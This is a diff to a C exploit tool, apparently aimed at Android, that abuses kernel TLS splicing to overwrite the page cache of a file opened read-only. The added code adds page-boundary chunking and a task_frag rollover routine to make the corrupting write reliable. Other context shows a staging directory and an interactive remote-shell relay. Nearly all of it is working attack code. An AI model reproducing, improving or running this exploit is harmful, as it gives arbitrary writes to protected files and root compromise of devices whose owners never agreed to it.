@@ -30,6 +30,14 @@
 #ifndef SPLICE_F_MORE
 #define SPLICE_F_MORE 4
 #endif
+#ifndef MSG_NOSIGNAL
+#define MSG_NOSIGNAL 0x4000
+#endif
+
+/* A TLS 1.2 AES-GCM record costs 5 header + 8 IV + 16 tag bytes, and the 16
+ * spliced filler bytes take the tag's room; all of them share the page with
+ * the spliced target range. */
+#include "dw_geometry.h"
 
 #define DEADMAN_PORT 45678
 #define DW_STAGE_DIR "/data/local/tmp/dwroot"
@@ -155,39 +163,125 @@ static int save_snapshot(const char *path, unsigned long off,
     return 0;
 }
 
+static int dw_page_size(void) {
+    long p = sysconf(_SC_PAGESIZE);
+    return (p > 0 && (p & (p - 1)) == 0) ? p : 4096;
+}
+
+static int dw_send_nosig(int fd, const void *buf, size_t len, int more) {
+    return (int)send(fd, buf, len, MSG_NOSIGNAL | (more ? MSG_MORE : 0));
+}
+
+/* Force current->task_frag to roll over. The kTLS TX scratch and the filler
+ * splice share it, and the record only lands when the frag begins at offset 0
+ * of a fresh compound page. */
+static int dw_roll_frag(size_t page) {
+    const size_t minimum = 32768;
+    size_t target = page > minimum ? page : minimum;
+    int pair[2] = {-1, -1};
+    int pipes[8][2];
+    unsigned char chunk[2048];
+    size_t pipe_index = 0;
+
+    for (size_t i = 0; i < 8; i++) { pipes[i][0] = -1; pipes[i][1] = -1; }
+    memset(chunk, 0, sizeof(chunk));
+    if (socketpair(AF_UNIX, SOCK_STREAM, 0, pair) < 0) return -1;
+    for (size_t i = 0; i < 8; i++) {
+        if (pipe(pipes[i]) < 0) {
+            for (size_t j = 0; j < 8; j++) {
+                if (pipes[j][0] >= 0) close(pipes[j][0]);
+                if (pipes[j][1] >= 0) close(pipes[j][1]);
+            }
+            close(pair[0]); close(pair[1]);
+            return -1;
+        }
+    }
+    while (target > 0) {
+        size_t n = target < sizeof(chunk) ? target : sizeof(chunk);
+        if (dw_send_nosig(pair[1], chunk, n, 0) != (int)n) goto fail;
+        if (syscall(SYS_splice, pair[0], NULL, pipes[pipe_index][1], NULL, n, 0) != (ssize_t)n)
+            goto fail;
+        target -= n;
+        pipe_index = (pipe_index + 1) % 8;
+    }
+    for (size_t i = 0; i < 8; i++) { close(pipes[i][1]); close(pipes[i][0]); }
+    close(pair[1]); close(pair[0]);
+    return 0;
+fail:
+    for (size_t i = 0; i < 8; i++) {
+        if (pipes[i][1] >= 0) close(pipes[i][1]);
+        if (pipes[i][0] >= 0) close(pipes[i][0]);
+    }
+    close(pair[1]); close(pair[0]);
+    return -1;
+}
+
 static int dw_write_pagecache(const char *path, off_t off, const unsigned char *payload, size_t plen) {
     int target = open(path, O_RDONLY);
     if (target < 0) { perror("open target"); return 1; }
-    unsigned char before[4096], after[4096];
+    const size_t page = (size_t)dw_page_size();
+    unsigned char before[8192], after[8192];
     if (plen > sizeof(before)) { fprintf(stderr, "payload too big\n"); close(target); return 1; }
     if (pread(target, before, plen, off) != (ssize_t)plen) { perror("pread before"); close(target); return 1; }
-    int s = socket(AF_INET, SOCK_STREAM, 0);
-    if (s < 0) { perror("socket"); close(target); return 1; }
-    struct sockaddr_in a; memset(&a, 0, sizeof(a)); a.sin_family = AF_INET; a.sin_addr.s_addr = htonl(INADDR_LOOPBACK); a.sin_port = 0;
-    if (bind(s, (struct sockaddr *)&a, sizeof(a)) < 0) { perror("bind"); close(s); close(target); return 1; }
-    socklen_t alen = sizeof(a); getsockname(s, (struct sockaddr *)&a, &alen);
-    if (connect(s, (struct sockaddr *)&a, sizeof(a)) < 0) { perror("connect"); close(s); close(target); return 1; }
-    int one = 1; setsockopt(s, IPPROTO_TCP, TCP_NODELAY, &one, sizeof(one));
-    if (setsockopt(s, IPPROTO_TCP, TCP_ULP, "tls", 4) < 0) { perror("TCP_ULP"); close(s); close(target); return 1; }
-    struct tls12_crypto_info_aes_gcm_128 ci; memset(&ci, 0, sizeof(ci));
-    ci.info.version = TLS_1_2_VERSION; ci.info.cipher_type = TLS_CIPHER_AES_GCM_128;
-    if (setsockopt(s, SOL_TLS, TLS_TX, &ci, sizeof(ci)) < 0) { perror("TLS_TX"); close(s); close(target); return 1; }
-    int p[2]; if (pipe(p) < 0) { perror("pipe"); close(s); close(target); return 1; }
-    int sp[2]; if (socketpair(AF_UNIX, SOCK_STREAM, 0, sp) < 0) { perror("socketpair"); close(s); close(target); return 1; }
-    char filler[16]; memset(filler, 'C', sizeof(filler));
-    if (lseek(target, off, SEEK_SET) < 0) { perror("lseek"); return 1; }
-    if (syscall(SYS_splice, target, NULL, p[1], NULL, plen, 0) != (ssize_t)plen) { perror("splice target->pipe"); return 1; }
-    if (syscall(SYS_splice, p[0], NULL, s, NULL, plen, SPLICE_F_MORE) != (ssize_t)plen) { perror("splice pipe->tls"); return 1; }
-    if (send(sp[0], filler, 16, 0) != 16) { perror("send filler"); return 1; }
-    if (syscall(SYS_splice, sp[1], NULL, p[1], NULL, 16, 0) != 16) { perror("splice filler->pipe"); return 1; }
-    if (syscall(SYS_splice, p[0], NULL, s, NULL, 16, SPLICE_F_MORE) != 16) { perror("splice pipe->tls filler"); return 1; }
-    ssize_t n = send(s, payload, plen, MSG_MORE);
-    if (n != (ssize_t)plen) { perror("send payload"); return 1; }
-    (void)send(s, "Z", 1, 0);
-    if (pread(target, after, plen, off) != (ssize_t)plen) { perror("pread after"); return 1; }
+
+    /* Never let a record cross a page boundary: the TLS header/IV/tag and the
+     * 16 filler bytes share the page with the spliced target range. */
+    size_t pos = 0;
+    while (pos < plen) {
+        size_t n = dw_chunk_limit(page, (size_t)off + pos);
+        int s = -1, p[2] = {-1, -1}, sp[2] = {-1, -1};
+        int ok = 0;
+
+        if (n > plen - pos) n = plen - pos;
+
+        s = socket(AF_INET, SOCK_STREAM, 0);
+        if (s < 0) { perror("socket"); break; }
+        struct sockaddr_in a; memset(&a, 0, sizeof(a));
+        a.sin_family = AF_INET; a.sin_addr.s_addr = htonl(INADDR_LOOPBACK); a.sin_port = 0;
+        if (bind(s, (struct sockaddr *)&a, sizeof(a)) < 0) { perror("bind"); break; }
+        socklen_t alen = sizeof(a); getsockname(s, (struct sockaddr *)&a, &alen);
+        if (connect(s, (struct sockaddr *)&a, sizeof(a)) < 0) { perror("connect"); break; }
+        int one = 1; setsockopt(s, IPPROTO_TCP, TCP_NODELAY, &one, sizeof(one));
+        if (setsockopt(s, IPPROTO_TCP, TCP_ULP, "tls", 4) < 0) { perror("TCP_ULP"); break; }
+        struct tls12_crypto_info_aes_gcm_128 ci; memset(&ci, 0, sizeof(ci));
+        ci.info.version = TLS_1_2_VERSION; ci.info.cipher_type = TLS_CIPHER_AES_GCM_128;
+        if (setsockopt(s, SOL_TLS, TLS_TX, &ci, sizeof(ci)) < 0) { perror("TLS_TX"); break; }
+        if (pipe(p) < 0) { perror("pipe"); break; }
+        if (socketpair(AF_UNIX, SOCK_STREAM, 0, sp) < 0) { perror("socketpair"); break; }
+
+        if (dw_roll_frag(page) != 0) { perror("frag rollover"); break; }
+        off_t cur = off + (off_t)pos;
+        if (syscall(SYS_splice, target, &cur, p[1], NULL, n, 0) != (ssize_t)n) {
+            perror("splice target->pipe"); break;
+        }
+        if (syscall(SYS_splice, p[0], NULL, s, NULL, n, SPLICE_F_MORE) != (ssize_t)n) {
+            perror("splice pipe->tls"); break;
+        }
+        char filler[16]; memset(filler, 'C', sizeof(filler));
+        if (dw_send_nosig(sp[0], filler, 16, 0) != 16) { perror("send filler"); break; }
+        if (syscall(SYS_splice, sp[1], NULL, p[1], NULL, 16, 0) != 16) {
+            perror("splice filler->pipe"); break;
+        }
+        if (syscall(SYS_splice, p[0], NULL, s, NULL, 16, SPLICE_F_MORE) != 16) {
+            perror("splice pipe->tls filler"); break;
+        }
+        if (dw_send_nosig(s, payload + pos, n, 1) != (int)n) { perror("send payload"); break; }
+        (void)dw_send_nosig(s, "Z", 1, 0);
+        ok = 1;
+
+        if (p[0] >= 0) close(p[0]);
+        if (p[1] >= 0) close(p[1]);
+        if (sp[0] >= 0) close(sp[0]);
+        if (sp[1] >= 0) close(sp[1]);
+        if (s >= 0) close(s);
+        if (!ok) { close(target); return 1; }
+        pos += n;
+    }
+
+    if (pread(target, after, plen, off) != (ssize_t)plen) { perror("pread after"); close(target); return 1; }
     size_t changed = 0; for (size_t i = 0; i < plen; i++) if (before[i] != after[i]) changed++;
     fprintf(stderr, "payload=%zu changed=%zu\n", plen, changed);
-    close(p[0]); close(p[1]); close(sp[0]); close(sp[1]); close(s); close(target);
+    close(target);
     return changed ? 0 : 10;
 }
 
@@ -293,7 +387,7 @@ static int cmd_shell(int argc, char **argv) {
         close(s); return 0;
     }
     /* interactive: relay stdin->socket and socket->stdout */
-    int in = 0, out = 1;
+    int in = 0;
     fd_set rfds; int maxfd = s > in ? s : in;
     char b[4096];
     for (;;) {
